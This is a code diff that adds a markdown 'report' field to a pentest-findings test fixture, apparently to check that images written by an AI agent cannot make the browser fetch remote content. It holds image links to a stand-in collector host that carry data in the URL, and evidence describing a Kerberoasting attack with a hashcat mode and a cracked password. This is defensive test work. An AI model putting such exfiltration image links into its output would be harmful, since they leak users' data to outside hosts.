@@ -862,6 +862,9 @@ export const findings: Finding[] = [
     severity: "high",
     status: "pending",
     ticket_id: "",
+    // Agent-written images (GHSA-p3h6): none of these may make the browser fetch; e2e/markdown-remote-content.spec.ts.
+    report:
+      "## Vulnerability Overview\n\nThe service account `svc_sql` is Kerberoastable.\n\n![exfil](https://collector.invalid/p.png?d=svc_sql)\n\n![relative](/api/tasks)\n\n![protocol-relative](//collector.invalid/q.png)\n\n![svg](data:image/svg+xml;base64,PHN2Zy8+)\n\n![pixel](data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==)\n\n[reference][r]\n\n![ref-image][r]\n\n[r]: https://collector.invalid/r.png\n",
     summary: "Domain service account svc_sql is Kerberoastable with a weak password",
     evidence: "GetUserSPNs requested svc_sql's TGS; hashcat -m 13100 cracked Sql@2020 offline; the account is in the SQL admin group.",
     intent_id: "i12",
